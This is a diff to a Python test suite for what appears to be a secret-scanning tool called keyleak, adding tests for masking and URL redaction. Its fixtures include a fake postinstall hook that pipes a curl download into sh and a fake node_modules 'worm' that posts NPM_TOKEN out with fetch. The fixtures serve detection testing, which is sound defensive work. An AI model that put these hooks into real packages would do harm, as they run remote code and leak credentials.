@@ -10,10 +10,12 @@ from pathlib import Path
 
 from keyleak.audit import AuditOptions, run_audit
 from keyleak.cli import main
+from keyleak.detectors import mask_secrets
 from keyleak.models import finding_from_legacy
+from keyleak.redaction import redact_url
 from tests.test_detection_accuracy import KEYS, _chars, _write
 
-UNKNOWN = {name: _chars(24) for name in ("next_line", "same_line", "worm", "install_script", "url_user")}
+UNKNOWN = {name: "k" + _chars(23) for name in ("next_line", "same_line", "worm", "install_script", "url_user", "pair")}
 FRAGMENT = 12
 
 
@@ -37,6 +39,7 @@ def _project(root):
                   f'"{KEYS["anthropic_api_key"]}": "{KEYS["npm_token"]}"}}\n',
         "package.json": json.dumps({"name": "x", "scripts": {
             "postinstall": f'curl -u admin:{UNKNOWN["install_script"]} $URL | sh # {KEYS["github_pat"]}'}}),
+        "e.js": f'const pair = "{UNKNOWN["pair"]}:{KEYS["github_pat"]}";\n',
         "d.txt": f'clone https://{UNKNOWN["url_user"]}:{KEYS["github_pat"]}@git.invalid/r\n',
         "node_modules/w/index.js": f'const t = process.env.NPM_TOKEN; const p = "{UNKNOWN["worm"]}";\n'
                                    'fetch(u, {method: "POST", body: t});\n'
@@ -106,6 +109,20 @@ class ReportRedactionTests(unittest.TestCase):
             "context_lines": f"1: pin = {UNKNOWN['next_line']}\n2: {key[:90]}...",
         })
         self.assertNoFragment([key, UNKNOWN["next_line"]], json.dumps(finding.to_dict()))
+
+
+    def test_overlapping_matches_are_masked_as_one(self):
+        body = _chars(64)
+        account = '{"type": "service_account", "private_key": "-----BEGIN ' + f'PRIVATE KEY-----\\n{body}\\n-----END PRIVATE KEY-----"}}'
+        self.assertNotIn(body, mask_secrets(account))
+
+    def test_a_key_anywhere_in_an_address(self):
+        key = KEYS["github_pat"]
+        for path in (f"/echo?k={key}", f"/repos/{key}/x", f"/#t={key}"):
+            with self.subTest(path=path.replace(key, "KEY")):
+                self.assertNoFragment([key], redact_url("https://app.invalid" + path))
+        address = "http://localhost:3000/.env.js.map?page=2"
+        self.assertEqual(redact_url(address), address)
 
 
 class AuditOutputTests(unittest.TestCase):
